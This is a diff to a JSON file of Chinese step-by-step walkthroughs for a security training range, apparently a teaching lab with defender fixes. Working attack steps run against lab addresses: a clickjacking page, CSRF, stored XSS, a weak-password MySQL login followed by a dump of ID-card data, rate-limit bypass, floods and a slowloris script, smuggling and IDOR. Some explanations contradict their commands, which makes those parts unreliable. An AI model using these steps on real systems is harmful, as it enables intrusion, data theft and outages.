@@ -1,21 +1,30 @@
 {
   "clickjack": [
     {
-      "label": "查看目标页面",
-      "does": "在浏览器中打开演示站的「账户」页面，按 F12 切换到「元素」面板，选中「危险操作」卡片中的「注销账户」按钮",
-      "why": "该按钮宽 108、高 48，上边缘距窗口顶部 754；页面主体固定 900 宽并居中，按钮左边缘在中心线左侧 407px",
+      "label": "打开账户页并选中注销按钮",
+      "does": "在浏览器中打开演示站的账户页面，按 F12 打开开发者工具，切到「元素」面板，选中「危险操作」卡片里的「注销账户」按钮",
+      "why": "选中后右侧「布局」或盒模型里能看到尺寸：宽 108、高 48。",
       "hot": [
-        "宽 108",
-        "高 48",
-        "754",
-        "407"
-      ],
-      "lines": [
-        "在「控制台」执行 document.querySelector(\".dangerbtn\").getBoundingClientRect()，可一次取得 left、top、width、height",
-        "演示站样式里给 html 加了 scrollbar-gutter: stable，滚动条固定占位，页面居中宽度不随滚动条出现与否摆动",
-        "诱饵画在攻击页上，两个页面共用同一条中心线，所以用 calc(50% - 407px) 定位，不照抄 left 的绝对值",
-        "top 754 只与页面上方内容高度有关，内容增减都会改变该值，演示前按当前窗口重量一次"
+        "108",
+        "48"
       ]
+    },
+    {
+      "label": "量出按钮的尺寸和位置",
+      "does": "保持按钮在「元素」面板里选中，切到「控制台」，粘贴下面两行并回车",
+      "why": "攻击页要按这四个数把诱饵盖上去：width 108、height 48 决定诱饵多大，top 754 和 left 决定盖在哪。left 不用记死数，它等于窗口宽度的一半减 407——页面主体固定 900 宽并居中，按钮左边缘总在中心线左边 407px，所以攻击页写 calc(50% - 407px)，窗口多宽都能压在同一条线上。top 是绝对值，窗口宽度或页面上方内容变了要重新量，窗口小于 900 时排版会换行，先把窗口拉到 1280 以上",
+      "hot": [
+        "108",
+        "48",
+        "754",
+        "407",
+        "calc(50% - 407px)"
+      ],
+      "hotcode": [
+        "$0.getBoundingClientRect",
+        "window.innerWidth"
+      ],
+      "cmd": "$0.getBoundingClientRect()\nwindow.innerWidth\n\n// $0 没反应时用这一行代替第一行\ndocument.querySelector(\".dangerbtn\").getBoundingClientRect()"
     },
     {
       "label": "确认页面可被嵌入",
@@ -34,7 +43,7 @@
     {
       "label": "撰写页面代码",
       "does": "粘贴以下内容并回车",
-      "why": "iframe 铺满窗口直接显示账户页，诱饵按钮「保存资料」按中心线偏移盖在「注销账户」上；两者尺寸一致，位置由同一组数值决定",
+      "why": "iframe 铺满窗口直接显示账户页，诱饵按钮「保存资料」按中心线偏移盖在「注销账户」上；两者尺寸一致，位置由同一组数值决定\niframe 使用 position: absolute 与 inset: 0 铺满窗口，页面外观与真实账户页一致\nleft: calc(50% - 407px)：窗口中心线减 407px 即按钮左边缘，攻击页与账户页共用这条中心线\ntop: 754px、width: 108px、height: 48px：与第 1 步测量结果一致\npointer-events: none：诱饵不接收点击，点击落到下层 iframe 的真实按钮上",
       "cmd": "<meta charset=\"utf-8\">\n<style>\n  body { margin:0; }\n  iframe { position:absolute; inset:0; width:100%; height:100%; border:0; }\n  .decoy {\n    position:absolute;\n    left:calc(50% - 407px);\n    top:754px;\n    width:108px;\n    height:48px;\n    border:0;\n    border-radius:10px;\n    background:#c66b3d;\n    color:#fff;\n    font-size:15px;\n    pointer-events:none;\n  }\n</style>\n<iframe src=\"http://127.0.0.1:19002/account\"></iframe>\n<button class=\"decoy\">保存资料</button>",
       "hot": [
         "407",
@@ -48,12 +57,6 @@
         "width:108px",
         "height:48px",
         "pointer-events:none"
-      ],
-      "lines": [
-        "iframe 使用 position: absolute 与 inset: 0 铺满窗口，页面外观与真实账户页一致",
-        "left: calc(50% - 407px)：窗口中心线减 407px 即按钮左边缘，攻击页与账户页共用这条中心线",
-        "top: 754px、width: 108px、height: 48px：与第 1 步测量结果一致",
-        "pointer-events: none：诱饵不接收点击，点击落到下层 iframe 的真实按钮上"
       ]
     },
     {
@@ -128,17 +131,12 @@
     {
       "label": "查看取消报名的请求",
       "does": "在浏览器中打开「我的报名」页，切换到「网络」面板，点击一次「取消报名」，记录该请求",
-      "why": "取消报名是一条 GET 请求，地址中只带事件编号，没有令牌，也不校验来源",
+      "why": "取消报名是一条 GET 请求，地址中只带事件编号，没有令牌，也不校验来源\n请求行为 GET /cancel?event=1，浏览器地址栏直接访问同一地址也能取消\n请求中没有 CSRF 令牌，也没有 Referer 或 Origin 校验\n服务端只依据 cookie 判断是谁，任何能触发该地址的一方都会以受害者身份执行",
       "hot": [
         "GET",
         "事件编号",
         "没有令牌",
         "不校验来源"
-      ],
-      "lines": [
-        "请求行为 GET /cancel?event=1，浏览器地址栏直接访问同一地址也能取消",
-        "请求中没有 CSRF 令牌，也没有 Referer 或 Origin 校验",
-        "服务端只依据 cookie 判断是谁，任何能触发该地址的一方都会以受害者身份执行"
       ]
     },
     {
@@ -403,16 +401,11 @@
     {
       "label": "查看名单页",
       "does": "在浏览器中打开报名名单页，切换到「元素」面板，查看备注列",
-      "why": "备注在模板里用 | safe 输出，Jinja2 的自动转义被关掉，数据库里存的 HTML 会原样进入页面",
+      "why": "备注在模板里用 | safe 输出，Jinja2 的自动转义被关掉，数据库里存的 HTML 会原样进入页面\n模板位置：deploy/range/demos/xss/templates/list.html，备注那一格写的是 {{ r.note | safe }}\n其他字段没有加 | safe，会被转义成文本，只有备注是原样输出\n任何人在备注里写一段脚本，所有打开名单页的人都会执行",
       "hot": [
         "| safe",
         "自动转义被关掉",
         "原样进入页面"
-      ],
-      "lines": [
-        "模板位置：deploy/range/demos/xss/templates/list.html，备注那一格写的是 {{ r.note | safe }}",
-        "其他字段没有加 | safe，会被转义成文本，只有备注是原样输出",
-        "任何人在备注里写一段脚本，所有打开名单页的人都会执行"
       ]
     },
     {
@@ -543,13 +536,8 @@
     {
       "label": "扫描数据库端口",
       "does": "在攻击机容器中执行以下命令",
-      "why": "3306 开着，说明库直接暴露在攻击段上",
+      "why": "3306 开着，说明库直接暴露在攻击段上\nnmap 只扫一个端口，速度快\nopen 说明攻击段能直接连到数据库，不需要经过网关\n3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41",
       "cmd": "nmap -p 3306 10.20.10.41",
-      "lines": [
-        "nmap 只扫一个端口，速度快",
-        "open 说明攻击段能直接连到数据库，不需要经过网关",
-        "3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41"
-      ],
       "hot": [
         "3306",
         "open"
@@ -558,13 +546,8 @@
     {
       "label": "使用弱口令登录",
       "does": "在攻击机容器中执行以下命令",
-      "why": "弱口令 range/range123 直接登录成功，返回 range@% 和数据库版本",
+      "why": "弱口令 range/range123 直接登录成功，返回 range@% 和数据库版本\n--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商\n-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）\n-e 把 SQL 写在命令行里，执行完就退出",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 -e \"select current_user(), @@version;\"",
-      "lines": [
-        "--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商",
-        "-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）",
-        "-e 把 SQL 写在命令行里，执行完就退出"
-      ],
       "hot": [
         "range/range123",
         "登录成功"
@@ -573,12 +556,8 @@
     {
       "label": "查看库中的表",
       "does": "在攻击机容器中继续执行以下命令",
-      "why": "先确认库内的表结构，再选取敏感表",
+      "why": "先确认库内的表结构，再选取敏感表\n最后的 symbiont 是库名，等价于连上以后执行 use symbiont\nshow tables 列出所有表名",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"show tables like 'range_%';\"",
-      "lines": [
-        "最后的 symbiont 是库名，等价于连上以后执行 use symbiont",
-        "show tables 列出所有表名"
-      ],
       "hot": [
         "range_%",
         "表结构"
@@ -587,12 +566,8 @@
     {
       "label": "读取用户数据",
       "does": "在攻击机容器中继续执行以下命令",
-      "why": "整表可读，即通常所说的拖库；身份证号是完整值",
+      "why": "整表可读，即通常所说的拖库；身份证号是完整值\nlimit 20 先查看前 20 条，确认能读就不用全拖\n只读账号也能整表读，说明权限给大了",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"select device_id,name,phone,id_card from range_users limit 20;\"",
-      "lines": [
-        "limit 20 先查看前 20 条，确认能读就不用全拖",
-        "只读账号也能整表读，说明权限给大了"
-      ],
       "hot": [
         "整表可读",
         "拖库",
@@ -643,13 +618,8 @@
     {
       "label": "更换身份再发起 40 次请求",
       "does": "在攻击机容器中执行以下命令",
-      "why": "每个请求换一个 XFF，等于每次都换了个人",
+      "why": "每个请求换一个 XFF，等于每次都换了个人\n循环里把 XFF 的最后一段换成 $i\n40 个请求落在 40 个不同的限流键上\n结果全是 200，没有一个 429",
       "cmd": "for i in $(seq 1 40); do curl -k -s -o /dev/null -w \"%{http_code}\\n\" -H \"X-Forwarded-For: 6.6.6.$i\" https://10.20.10.10:8443/api/v1/health; done | sort | uniq -c",
-      "lines": [
-        "循环里把 XFF 的最后一段换成 $i",
-        "40 个请求落在 40 个不同的限流键上",
-        "结果全是 200，没有一个 429"
-      ],
       "hot": [
         "每个请求更换一个 XFF",
         "全都是 200"
@@ -658,11 +628,8 @@
     {
       "label": "防守方：改用真实来源",
       "does": "在网关配置里把键改回 $binary_remote_addr，reload",
-      "why": "按连接的真实地址计数，客户端改不了",
+      "why": "按连接的真实地址计数，客户端改不了\n限流键和共享内存只在网关启动时建，改完要重启网关；reload 会沿用旧的那块",
       "cmd": "limit_req_zone  $binary_remote_addr zone=api_limit:10m rate=8r/s;\ndocker restart range-gateway",
-      "lines": [
-        "限流键和共享内存只在网关启动时建，改完要重启网关；reload 会沿用旧的那块"
-      ],
       "hot": [
         "$binary_remote_addr",
         "客户端无法伪造"
@@ -691,13 +658,8 @@
     {
       "label": "在控制台尝试伪造",
       "does": "F12 →「控制台」，粘这一行回车",
-      "why": "浏览器禁止页面设置这类请求头",
+      "why": "浏览器禁止页面设置这类请求头\nfetch 发一次同源 GET，试着把 X-Forwarded-For 设成 6.6.6.6\n这一步用来确认浏览器里能不能自己指定这个头\n结果以接口回显的 client_ip 为准",
       "cmd": "fetch('https://localhost/api/v1/health', { headers: { 'X-Forwarded-For': '6.6.6.6' } })",
-      "lines": [
-        "fetch 发一次同源 GET，试着把 X-Forwarded-For 设成 6.6.6.6",
-        "这一步用来确认浏览器里能不能自己指定这个头",
-        "结果以接口回显的 client_ip 为准"
-      ],
       "hot": [
         "禁止页面设置",
         "请求头"
@@ -726,13 +688,8 @@
     {
       "label": "防守方：修改网关配置",
       "does": "在网关配置里，改成用真实来源覆盖",
-      "why": "客户端给的头不可信",
+      "why": "客户端给的头不可信\nproxy_set_header X-Forwarded-For：网关转发时写这个头\n$remote_addr：网关看到的真实对端地址\n用真实地址覆盖客户端传来的值，伪造的就不再生效",
       "cmd": "proxy_set_header X-Forwarded-For $remote_addr;",
-      "lines": [
-        "proxy_set_header X-Forwarded-For：网关转发时写这个头",
-        "$remote_addr：网关看到的真实对端地址",
-        "用真实地址覆盖客户端传来的值，伪造的就不再生效"
-      ],
       "hot": [
         "$remote_addr",
         "不可信"
@@ -762,13 +719,8 @@
     {
       "label": "并发发起 100 个请求",
       "does": "在攻击机容器中执行以下命令",
-      "why": "网关不限并发，全都会转给后端",
+      "why": "网关不限并发，全都会转给后端\n行尾的 & 把请求放进后台，100 个同时发\n每个请求带不同的设备 id，避免落同一个存档\n按状态码计数",
       "cmd": "for i in $(seq 1 100); do curl -k -s -o /dev/null -w \"%{http_code}\\n\" https://10.20.10.10:8443/api/v1/saves/0 -H \"X-Device-Id: burst-$i\" & done | sort | uniq -c",
-      "lines": [
-        "行尾的 & 把请求放进后台，100 个同时发",
-        "每个请求带不同的设备 id，避免落同一个存档",
-        "按状态码计数"
-      ],
       "hot": [
         "100",
         "不限制并发"
@@ -787,11 +739,8 @@
     {
       "label": "防守方：恢复限流与连接数限制",
       "does": "在网关配置里把两条加回 /api/，reload",
-      "why": "并发有上限，一批请求压不满后端",
+      "why": "并发有上限，一批请求压不满后端\n限流键和共享内存只在网关启动时建，改完要重启网关；reload 会沿用旧的那块",
       "cmd": "limit_req  zone=api_limit burst=20 nodelay;\nlimit_conn conn_limit 20;\ndocker restart range-gateway",
-      "lines": [
-        "限流键和共享内存只在网关启动时建，改完要重启网关；reload 会沿用旧的那块"
-      ],
       "hot": [
         "limit_req",
         "limit_conn",
@@ -811,13 +760,8 @@
     {
       "label": "生成超大请求体",
       "does": "在攻击机容器中执行以下命令",
-      "why": "50MB 的 JSON，业务正常请求只有几百字节",
+      "why": "50MB 的 JSON，业务正常请求只有几百字节\n'x'*50*1024*1024 生成 50MB 的填充串\n包成 {\"save_data\": {...}} 的接口结构\n写进 /work/big.json",
       "cmd": "python3 -c \"open('/work/big.json','w').write('{\\\"save_data\\\":{\\\"pad\\\":\\\"' + 'x'*50*1024*1024 + '\\\"}}')\"",
-      "lines": [
-        "'x'*50*1024*1024 生成 50MB 的填充串",
-        "包成 {\"save_data\": {...}} 的接口结构",
-        "写进 /work/big.json"
-      ],
       "hot": [
         "50MB",
         "不设请求体上限"
@@ -826,13 +770,8 @@
     {
       "label": "发送到接口",
       "does": "在攻击机容器命令行接着执行以下命令",
-      "why": "网关不设上限，整个包会被收下",
+      "why": "网关不设上限，整个包会被收下\n--data-binary 把整个文件当正文发\n-w 里的 %{http_code} 和 %{time_total} 直接给出状态码和耗时\n回 200 说明 50MB 被收下了，回 413 才是网关拦住了",
       "cmd": "curl -k -s -o /dev/null -w \"HTTP %{http_code} 用时 %{time_total}s\\n\" -X PUT --data-binary @/work/big.json -H \"Content-Type: application/json\" -H \"X-Device-Id: body-probe-01\" https://10.20.10.10:8443/api/v1/saves/0",
-      "lines": [
-        "--data-binary 把整个文件当正文发",
-        "-w 里的 %{http_code} 和 %{time_total} 直接给出状态码和耗时",
-        "回 200 说明 50MB 被收下了，回 413 才是网关拦住了"
-      ],
       "hot": [
         "200",
         "被接收"
@@ -872,13 +811,8 @@
     {
       "label": "建立 300 个半截连接",
       "does": "在攻击机容器中执行以下命令，执行期间保持该进程",
-      "why": "每个连接只发送一半请求头，长期占用一个连接位；本关超时被放到 300 秒，单个连接能占满 5 分钟",
+      "why": "每个连接只发送一半请求头，长期占用一个连接位；本关超时被放到 300 秒，单个连接能占满 5 分钟\ncreate_connection 建立 20 条 TCP 连接\n每条只发请求行和部分头，不发结尾空行，请求永远不完整\n然后 sleep，连接一直挂着",
       "cmd": "python3 - <<'PY'\nimport socket, time\nconns = []\nfor i in range(300):\n    s = socket.create_connection(('10.20.10.10', 8443), timeout=5)\n    s.sendall(b'GET /api/v1/health HTTP/1.1\\r\\nHost: localhost\\r\\n')\n    conns.append(s)\nprint('已占住', len(conns), '个连接，保持 120 秒')\ntime.sleep(120)\nPY",
-      "lines": [
-        "create_connection 建立 20 条 TCP 连接",
-        "每条只发请求行和部分头，不发结尾空行，请求永远不完整",
-        "然后 sleep，连接一直挂着"
-      ],
       "hot": [
         "300 个",
         "占用一个连接位",
@@ -958,16 +892,11 @@
     {
       "label": "记录结论",
       "does": "对照上面两层的记录",
-      "why": "一条报文进去，后端执行了两条请求；夹带的那条可以换成读别人资料或改别人报名的接口，前端与日志都查不到",
+      "why": "一条报文进去，后端执行了两条请求；夹带的那条可以换成读别人资料或改别人报名的接口，前端与日志都查不到\n走私成立的前提是前后两层对报文边界的判断不一致：代理按 Content-Length，后端按自己的规则往下切\n现实里的危害主要是绕过前端的鉴权与限流：夹带的请求由后端直接执行，前面的网关看不到\n这一关的旧版链路是单独一个容器（range-smuggling-legacy），只在演示这一关时启动",
       "hot": [
         "一条报文",
         "执行了两条请求",
         "查不到"
-      ],
-      "lines": [
-        "走私成立的前提是前后两层对报文边界的判断不一致：代理按 Content-Length，后端按自己的规则往下切",
-        "现实里的危害主要是绕过前端的鉴权与限流：夹带的请求由后端直接执行，前面的网关看不到",
-        "这一关的旧版链路是单独一个容器（range-smuggling-legacy），只在演示这一关时启动"
       ]
     },
     {
@@ -998,16 +927,11 @@
     {
       "label": "查看报名接口",
       "does": "在浏览器中打开活动详情页，提交一次报名，切换到「网络」面板查看 POST /signup 请求",
-      "why": "请求里只有一个设备号，没有登录态也没有令牌；服务端按这个设备号决定写谁的报名",
+      "why": "请求里只有一个设备号，没有登录态也没有令牌；服务端按这个设备号决定写谁的报名\n请求地址形如 /signup?device=alice-0001，设备号写在查询串里\n服务端在写入前会先建号：users 表里没有这个设备号就直接插一条\n设备号是普通字符串，随便编一个也能通过",
       "hot": [
         "POST /signup",
         "只有一个设备号",
         "没有登录态"
-      ],
-      "lines": [
-        "请求地址形如 /signup?device=alice-0001，设备号写在查询串里",
-        "服务端在写入前会先建号：users 表里没有这个设备号就直接插一条",
-        "设备号是普通字符串，随便编一个也能通过"
       ]
     },
     {
@@ -1065,15 +989,10 @@
     {
       "label": "查看请求地址",
       "does": "在浏览器中打开「我的报名」页，切换到「网络」面板查看请求地址",
-      "why": "请求地址中携带 device 参数，服务端按这个参数决定返回谁的报名记录",
+      "why": "请求地址中携带 device 参数，服务端按这个参数决定返回谁的报名记录\n请求形如 /my?device=alice-0001，设备号是普通字符串\n服务端优先采用地址里的 device，其次才看 cookie\n把参数换一个值，返回的就是另一个人的记录",
       "hot": [
         "device 参数",
         "决定返回谁的报名记录"
-      ],
-      "lines": [
-        "请求形如 /my?device=alice-0001，设备号是普通字符串",
-        "服务端优先采用地址里的 device，其次才看 cookie",
-        "把参数换一个值，返回的就是另一个人的记录"
       ]
     },
     {
@@ -1281,13 +1200,8 @@
     {
       "label": "撰写批量脚本",
       "does": "在攻击机容器中写入以下内容",
-      "why": "每个设备号发一次报名，间隔 0.2 秒以避开按 IP 的限流",
+      "why": "每个设备号发一次报名，间隔 0.2 秒以避开按 IP 的限流\nprintf \"bulk-%04d\" 生成 bulk-0001 到 bulk-0040\n每次 PUT 换一个 X-Device-Id，服务端没见过就建号\nsleep 0.2 间隔 200 毫秒，避开按 IP 的限流",
       "cmd": "for i in $(seq 1 40); do\n  id=$(printf \"bulk-%04d\" $i)\n  curl -k -s -o /dev/null -X POST \"https://10.20.10.10:8443/api/v1/signups\" \\\n    -H \"Content-Type: application/json\" -H \"X-Device-Id: $id\" \\\n    -d '{\"event_id\":1,\"name\":\"批量账号\",\"phone\":\"13900000000\",\"id_card\":\"110101199001010000\"}'\n  sleep 0.2\ndone",
-      "lines": [
-        "printf \"bulk-%04d\" 生成 bulk-0001 到 bulk-0040",
-        "每次 PUT 换一个 X-Device-Id，服务端没见过就建号",
-        "sleep 0.2 间隔 200 毫秒，避开按 IP 的限流"
-      ],
       "hot": [
         "40 个设备号",
         "0.2 秒"
@@ -1367,14 +1281,8 @@
     {
       "label": "获取接口清单",
       "does": "在攻击机容器中继续执行以下命令",
-      "why": "返回完整 OpenAPI 描述，含各接口的路径、方法、参数与字段",
+      "why": "返回完整 OpenAPI 描述，含各接口的路径、方法、参数与字段\npaths：每个接口的路径，值里是方法（get、post、put）\nparameters：路径参数、查询参数，以及必填与否\nrequestBody：请求体结构，字段名、类型、是否可选\nresponses：返回结构，能直接看出数据长什么样",
       "cmd": "curl -k -s https://10.20.10.10:8443/openapi.json",
-      "lines": [
-        "paths：每个接口的路径，值里是方法（get、post、put）",
-        "parameters：路径参数、查询参数，以及必填与否",
-        "requestBody：请求体结构，字段名、类型、是否可选",
-        "responses：返回结构，能直接看出数据长什么样"
-      ],
       "hot": [
         "完整 OpenAPI",
         "路径、方法、参数与字段"
@@ -1383,13 +1291,8 @@
     {
       "label": "整理接口列表",
       "does": "在攻击机容器中将路径与方法整理为每行一条",
-      "why": "无需阅读整份 JSON 即可列出接口清单",
+      "why": "无需阅读整份 JSON 即可列出接口清单\njson.load 读 stdin，把响应解析成对象\nd['paths'] 是路径表，里面每一项的键就是 HTTP 方法\n循环打印「方法 路径」，一行一个接口",
       "cmd": "curl -k -s https://10.20.10.10:8443/openapi.json | python3 -c \"import json,sys;d=json.load(sys.stdin);[print(m.upper(),p) for p,v in d['paths'].items() for m in v]\"",
-      "lines": [
-        "json.load 读 stdin，把响应解析成对象",
-        "d['paths'] 是路径表，里面每一项的键就是 HTTP 方法",
-        "循环打印「方法 路径」，一行一个接口"
-      ],
       "hot": [
         "接口清单"
       ]
@@ -1468,13 +1371,8 @@
     {
       "label": "扫描数据库端口",
       "does": "在攻击机容器中执行以下命令",
-      "why": "3306 开着，说明库直接暴露在攻击段上",
+      "why": "3306 开着，说明库直接暴露在攻击段上\nnmap 只扫一个端口，速度快\nopen 说明攻击段能直接连到数据库，不需要经过网关\n3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41",
       "cmd": "nmap -p 3306 10.20.10.41",
-      "lines": [
-        "nmap 只扫一个端口，速度快",
-        "open 说明攻击段能直接连到数据库，不需要经过网关",
-        "3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41"
-      ],
       "hot": [
         "3306",
         "直接暴露"
@@ -1483,13 +1381,8 @@
     {
       "label": "使用弱口令登录",
       "does": "在攻击机容器中执行以下命令",
-      "why": "初始化时的口令没改，直接登录成功",
+      "why": "初始化时的口令没改，直接登录成功\n--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商\n-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）\n-e 把 SQL 写在命令行里，执行完就退出",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 -e \"select current_user(), @@version;\"",
-      "lines": [
-        "--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商",
-        "-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）",
-        "-e 把 SQL 写在命令行里，执行完就退出"
-      ],
       "hot": [
         "登录成功",
         "未修改"
@@ -1498,12 +1391,8 @@
     {
       "label": "查看账号权限",
       "does": "在攻击机容器命令行接着敲",
-      "why": "确认权限范围，知道能读哪些库",
+      "why": "确认权限范围，知道能读哪些库\nshow grants 列出这个账号的授权\n只有 SELECT，说明是只读运维账号，但数据已经全暴露",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 -e \"show grants;\"",
-      "lines": [
-        "show grants 列出这个账号的授权",
-        "只有 SELECT，说明是只读运维账号，但数据已经全暴露"
-      ],
       "hot": [
         "show grants",
         "权限范围"
@@ -1533,13 +1422,8 @@
     {
       "label": "扫描数据库端口",
       "does": "在攻击机容器中执行以下命令",
-      "why": "3306 开着，说明库直接暴露在攻击段上",
+      "why": "3306 开着，说明库直接暴露在攻击段上\nnmap 只扫一个端口，速度快\nopen 说明攻击段能直接连到数据库，不需要经过网关\n3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41",
       "cmd": "nmap -p 3306 10.20.10.41",
-      "lines": [
-        "nmap 只扫一个端口，速度快",
-        "open 说明攻击段能直接连到数据库，不需要经过网关",
-        "3306 是 MySQL 默认端口，靶标段里那台库的地址是 10.20.10.41"
-      ],
       "hot": [
         "3306"
       ]
@@ -1547,13 +1431,8 @@
     {
       "label": "使用弱口令登录",
       "does": "在攻击机容器中执行以下命令",
-      "why": "先拿到一个能登录的账号",
+      "why": "先拿到一个能登录的账号\n--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商\n-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）\n-e 把 SQL 写在命令行里，执行完就退出",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 -e \"select current_user(), @@version;\"",
-      "lines": [
-        "--ssl=0：服务端用自签证书，客户端默认校验证书会报 TLS 错误，这里跳过加密协商",
-        "-h 指定目标地址，-u 账号，-p 后面直接跟口令（不留空格）",
-        "-e 把 SQL 写在命令行里，执行完就退出"
-      ],
       "hot": [
         "登录"
       ]
@@ -1561,12 +1440,8 @@
     {
       "label": "读取全部用户名",
       "does": "在攻击机容器中继续执行以下命令",
-      "why": "账号清单本身即属敏感数据，含完整身份证号",
+      "why": "账号清单本身即属敏感数据，含完整身份证号\nusers 表里一行一个账号\n拿到清单后可以拿去撞库、发钓鱼邮件",
       "cmd": "mysql --ssl=0 -h 10.20.10.41 -u range -prange123 symbiont -e \"select device_id,name,phone,id_card from range_users;\"",
-      "lines": [
-        "users 表里一行一个账号",
-        "拿到清单后可以拿去撞库、发钓鱼邮件"
-      ],
       "hot": [
         "敏感数据",
         "完整身份证号"
